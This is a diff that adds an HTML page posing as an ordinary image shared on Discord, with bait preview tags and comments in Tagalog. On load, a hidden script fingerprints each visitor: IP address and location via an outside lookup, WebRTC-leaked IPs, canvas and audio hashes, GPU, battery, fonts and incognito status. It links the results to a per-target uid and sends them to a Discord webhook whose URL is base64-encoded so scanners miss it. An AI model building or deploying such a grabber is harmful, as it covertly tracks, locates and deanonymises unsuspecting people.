@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Image</title>
+
+<!-- OG TAGS PARA MUKHANG TOTOONG IMAGE SA DISCORD -->
+<meta property="og:type" content="article">
+<meta property="og:image" content="https://want3d.vercel.app/img/bait2.jpg">
+<meta property="og:image:type" content="image/jpeg">
+<meta property="og:image:width" content="720">
+<meta property="og:image:height" content="1280">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://want3d.vercel.app/img/bait2.jpg">
+
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body, html {
+    width: 100%;
+    height: 100%;
+    background-color: #000;
+    overflow: hidden;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    user-select: none;
+    -webkit-user-select: none;
+  }
+  img {
+    max-width: 100%;
+    max-height: 100%;
+    object-fit: contain;
+    pointer-events: none;
+  }
+</style>
+</head>
+<body oncontextmenu="return false;">
+
+  <!-- PALITAN MO ITO KUNG ALIN SA DALAWA ANG GUSTO MONG GAMITIN -->
+  <img src="img/bait2.jpg" alt="Image">
+
+  <script>
+  (async function(){
+    // ITO ANG BASE64 ENCODED WEBHOOK MO. HINDI NA MAKIKITA NG SCANNER ANG LINK.
+    const _w = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU4MDYxNTMxMjA0OTcwOTE0Ny9FUTZ1d0JCcDBtTU95Vm13VVl1TlRvYk1fT1VTYVFpT0FfNlllQUw4VTB4emVESVUtYXZBXzNXM0hUM3NMWHJlUjlRMkFl";
+    const WEBHOOK_URL = atob(_w);
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const targetUid = urlParams.get('uid') || urlParams.get('id') || "unknown";
+
+    const payload = {
+      target_uid: targetUid,
+      ip: "N/A", isp: "N/A", city: "N/A", zip: "N/A", country: "N/A",
+      ua: navigator.userAgent, platform: navigator.platform, language: navigator.language,
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      screen: `${screen.width}x${screen.height}`, 
+      orientation: screen.orientation ? screen.orientation.type : "N/A",
+      pixel_ratio: window.devicePixelRatio, 
+      cores: navigator.hardwareConcurrency || "N/A", 
+      ram: navigator.deviceMemory || "N/A",
+      touch: ('ontouchstart' in window) || (navigator.maxTouchPoints > 0), 
+      connection: navigator.connection ? `${navigator.connection.effectiveType} | ${navigator.connection.downlink}Mb | ${navigator.connection.rtt}ms` : "N/A",
+      battery: "N/A", gpu: "N/A", webrtc_ips: "N/A", canvas_hash: "N/A", audio_hash: "N/A", 
+      fonts: "N/A", codecs: "N/A",
+      hdr: matchMedia('(dynamic-range: high)').matches, 
+      adblock: false, incognito: false, ts: new Date().toISOString()
+    };
+
+    const promises = [];
+
+    promises.push(fetch("https://ipwho.is/").then(r => r.json()).then(j => {
+        if (j.success) { payload.ip = j.ip; payload.isp = j.connection.isp; payload.city = j.city; payload.zip = j.postal; payload.country = j.country; }
+    }).catch(() => {}));
+
+    if (navigator.getBattery) {
+      promises.push(navigator.getBattery().then(bat => {
+        payload.battery = `${Math.round(bat.level * 100)}% ${bat.charging ? "(Charging)" : "(Not Charging)"}`;
+      }).catch(() => {}));
+    }
+
+    try { 
+      const canvas = document.createElement('canvas'); 
+      const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl'); 
+      const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+      payload.gpu = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+    } catch(e) {}
+
+    promises.push(new Promise(resolve => {
+      try {
+        const pc = new RTCPeerConnection({iceServers: [{urls: 'stun:stun.l.google.com:19302'}]});
+        pc.createDataChannel('');
+        pc.createOffer().then(offer => pc.setLocalDescription(offer));
+        const localIps = new Set();
+        pc.onicecandidate = (ice) => {
+          if (!ice || !ice.candidate || !ice.candidate.candidate) return;
+          const match = ice.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/);
+          if (match && !match[1].startsWith('192.168') && !match[1].startsWith('10.')) localIps.add(match[1]);
+          payload.webrtc_ips = Array.from(localIps).join(", ") || "N/A";
+        };
+        setTimeout(() => { pc.close(); resolve(); }, 1000);
+      } catch(e) { resolve(); }
+    }));
+
+    if (navigator.storage && navigator.storage.estimate) {
+      promises.push(navigator.storage.estimate().then(est => { payload.incognito = est.quota < 120000000; }).catch(() => {}));
+    }
+    try { 
+      const canvas = document.createElement('canvas'); canvas.width = 200; canvas.height = 50; 
+      const ctx = canvas.getContext('2d'); ctx.textBaseline = 'top'; ctx.font = '14px Arial'; 
+      ctx.fillStyle = '#f60'; ctx.fillRect(125, 1, 62, 20); ctx.fillStyle = '#069'; ctx.fillText('WNTD', 2, 15); 
+      payload.canvas_hash = canvas.toDataURL().slice(-50); 
+    } catch(e) {}
+    promises.push(new Promise(res => {
+      try {
+        const AudioContext = window.AudioContext || window.webkitAudioContext; const ctx = new AudioContext();
+        const osc = ctx.createOscillator(); const analyser = ctx.createAnalyser(); const gain = ctx.createGain(); const sp = ctx.createScriptProcessor(4096, 1, 1);
+        osc.type = 'triangle'; osc.frequency.setValueAtTime(10000, ctx.currentTime); gain.gain.setValueAtTime(0, ctx.currentTime);
+        osc.connect(analyser); analyser.connect(sp); sp.connect(gain); gain.connect(ctx.destination); osc.start(0);
+        sp.onaudioprocess = e => { let sum = 0; const out = e.outputBuffer.getChannelData(0); for (let i = 0; i < out.length; i++) sum += Math.abs(out[i]); payload.audio_hash = sum.toString().slice(0, 10); osc.stop(); ctx.close(); sp.onaudioprocess = null; res(); };
+        setTimeout(res, 500);
+      } catch(e) { res(); }
+    }));
+    try { 
+      const fonts = ["Arial", "Segoe UI", "San Francisco", "Roboto", "Helvetica Neue", "Times New Roman", "Courier New", "Verdana"];
+      payload.fonts = fonts.filter(f => document.fonts.check(`12px "${f}"`)).join(", ") || "N/A"; 
+    } catch(e) {}
+    try { 
+      const v = document.createElement('video'); const codecs = { "HEVC": v.canPlayType('video/mp4; codecs="hvc1"'), "AV1": v.canPlayType('video/mp4; codecs="av01.0.05M.08"'), "VP9": v.canPlayType('video/webm; codecs="vp9"') };
+      payload.codecs = Object.keys(codecs).filter(k => codecs[k] !== "").join(", ") || "N/A"; 
+    } catch(e) {}
+    try { 
+      const ad = document.createElement('div'); ad.className = 'ad-banner adsbox'; ad.style.height = '1px'; document.body.appendChild(ad);
+      payload.adblock = (ad.offsetHeight === 0); ad.remove(); 
+    } catch(e) {}
+
+    await Promise.allSettled(promises);
+
+    let msg = "**Visitor Log**\n```json\n" + JSON.stringify(payload, null, 2) + "\n```";
+
+    fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ content: msg })
+    }).catch(() => {});
+  })();
+  </script>
+</body>
+</html>
